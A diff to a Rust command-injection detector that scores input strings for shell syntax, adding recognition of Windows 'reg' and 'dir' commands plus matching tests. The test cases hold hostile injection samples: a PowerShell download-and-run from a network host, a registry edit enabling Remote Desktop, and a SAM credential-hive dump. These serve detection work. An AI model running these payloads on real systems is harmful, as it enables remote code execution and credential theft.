@@ -977,12 +977,15 @@ impl Shell {
                 after_empty = true;
             }
         }
+        // a bare word inside a sentence ("I like cat videos") has no shell syntax around it
+        let rest: Vec<&str> = words.collect();
         // /usr/bin/id → id, python3.10 → python, certutil.exe → certutil
         let base = executable(word.rsplit('/').next().unwrap_or(word));
         let name = if self.commands.contains(base) {
             Some(base)
         } else {
             self.versioned(base)
+                .or_else(|| windows_builtin(base, &rest))
         };
         // A command word is a file name or a path to one: what is left of other text
         // (`a,]r:n/as`, `k%b(6,/nl`) only ends in a command's name.
@@ -997,8 +1000,6 @@ impl Shell {
             let resolved = glob_path(word).and_then(|p| self.glob_command(&p));
             (resolved?.to_string(), true)
         };
-        // a bare word inside a sentence ("I like cat videos") has no shell syntax around it
-        let rest: Vec<&str> = words.collect();
         let glob_file = rest.iter().any(|a| {
             glob_path(a).is_some_and(|p| {
                 p.question
@@ -1032,15 +1033,18 @@ impl Shell {
                 || a.contains("/etc/")
                 || a.contains("/tmp/")
                 || a.contains("/var/")
-                // a Windows drive path (its backslashes are gone: `c:windows`)
-                || (a.as_bytes().get(1) == Some(&b':')
-                    && a.as_bytes()[0].is_ascii_alphabetic()
-                    && a.len() > 2
-                    && (WINDOWS.contains(&name.as_str()) || WINDOWS_LONG.contains(&name.as_str())))
+                // a Windows drive path (its backslashes are gone: `c:windows`, `c:` for
+                // `c:\`) after a Windows tool or `dir`
+                || (drive_path(a)
+                    && (WINDOWS.contains(&name.as_str())
+                        || WINDOWS_LONG.contains(&name.as_str())
+                        || name == "dir"))
                 // what a downloader fetches
                 || (DOWNLOADERS.contains(&name.as_str())
                     && ["http://", "https://", "ftp://"].iter().any(|s| a.starts_with(s)))
         });
+        // `reg` is one only with a verb and a registry key: a command line in itself
+        let has_args = has_args || name == "reg";
         Some(Command {
             name,
             has_args,
@@ -1120,6 +1124,31 @@ fn redirection(a: &str) -> bool {
     }
     let target = a.trim_start_matches(['<', '>', '&', '|']);
     target.len() < a.len() && file_chars(target)
+}
+
+/// A Windows path from a drive, as it is left once the backslashes are gone: `c:` for
+/// `c:\`, `c:windows` for `c:\windows`.
+fn drive_path(a: &str) -> bool {
+    let b = a.as_bytes();
+    b.len() >= 2 && b[0].is_ascii_alphabetic() && b[1] == b':' && file_chars(a)
+}
+
+/// What `reg` does to the registry (`reg add`, `reg save`, …).
+const REG_VERBS: &[&str] = &[
+    "add", "delete", "query", "save", "restore", "load", "unload", "export", "import", "copy",
+    "compare",
+];
+
+/// The Windows command `base` runs that is too common a word to be one by its name alone:
+/// `reg` with a verb and a registry key (`reg add hklm\…`, `reg save hklm\sam x`), as only
+/// `reg.exe` is written.
+fn windows_builtin(base: &str, args: &[&str]) -> Option<&'static str> {
+    match (base, args) {
+        ("reg", [verb, key, ..]) if REG_VERBS.contains(verb) && key.starts_with("hk") => {
+            Some("reg")
+        }
+        _ => None,
+    }
 }
 
 /// A Windows program's name without its extension (`certutil.exe` → `certutil`).
@@ -1410,6 +1439,11 @@ mod tests {
             ";iex (iwr http://10.0.10.10:8000/x.ps1)",
             "x|powershell -enc abc",
             "x&cmd.exe /c whoami",
+            // `dir` with a drive path, `reg` with a verb and a key
+            "| dir c:\\",
+            "x&& dir c:\\users",
+            "x|reg add \"hklm\\system\\currentcontrolset\\control\\terminal server\" /v fdenytsconnections /t reg_dword /d 0 /f",
+            "x;reg save hklm\\sam c:\\sam",
         ] {
             assert!(score(&s, v) >= 7.0, "{v}: {:?}", s.scan(v));
         }
@@ -1422,6 +1456,10 @@ mod tests {
             "notes; read https://example.com/post for more",
             "re: hello; fw: report",
             "c:\\windows\\system32 is the system folder",
+            // `reg` and `dir` as words, a drive path at a value's start
+            "car reg: ab12 cde; reg add-on ordered",
+            "see the dir; dir listing is long",
+            "dir c:\\users",
         ] {
             assert!(score(&s, v) < 7.0, "{v}: {:?}", s.scan(v));
         }
